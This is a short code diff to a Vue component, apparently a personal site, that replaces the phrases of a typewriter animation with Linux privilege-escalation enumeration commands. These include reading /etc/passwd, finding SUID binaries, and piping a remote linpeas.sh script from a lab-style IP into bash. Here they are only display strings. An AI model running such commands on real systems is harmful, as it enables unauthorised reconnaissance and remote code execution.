@@ -8,11 +8,15 @@
 import { useTypewriter } from '@/composables/useTypewriter.js'
 
 const phrases = [
-  'cat /profile',
-  'ls projects/',
   'whoami',
-  'cat /field-notes',
-  'curl intelligence.0xj4f'
+  'ls -latr /home',
+  'ls -latr /opt',
+  'cat /etc/passwd | grep sh',
+  'sudo -l',
+  'find / -perm -4000 -type f 2>/dev/null',
+  'getcap -r / 2>/dev/null',
+  'cat /etc/crontab && ls -la /etc/cron*',
+  'curl http://10.10.10.10/linpeas.sh | bash'
 ]
 
 const { output } = useTypewriter({ phrases, speed: 55, pause: 1800, deleteSpeed: 28 })
